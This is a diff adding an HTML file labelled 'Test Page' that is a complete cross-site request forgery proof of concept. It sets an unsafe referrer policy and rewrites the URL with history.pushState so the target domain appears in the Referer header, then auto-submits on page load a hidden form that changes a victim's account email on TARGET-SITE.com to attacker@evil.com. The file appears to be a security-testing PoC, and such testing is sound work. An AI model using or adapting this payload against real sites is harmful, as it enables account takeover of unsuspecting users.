@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta name="referrer" content="unsafe-url">
+</head>
+<body>
+<h1>Test Page</h1>
+<form id="csrf-form" action="https://TARGET-SITE.com/change-email" method="POST">
+<input type="hidden" name="email" value="attacker@evil.com">
+</form>
+<script>
+history.pushState('', '', '/?TARGET-SITE.com');
+document.getElementById('csrf-form').submit();
+</script>
+</body>
+</html>
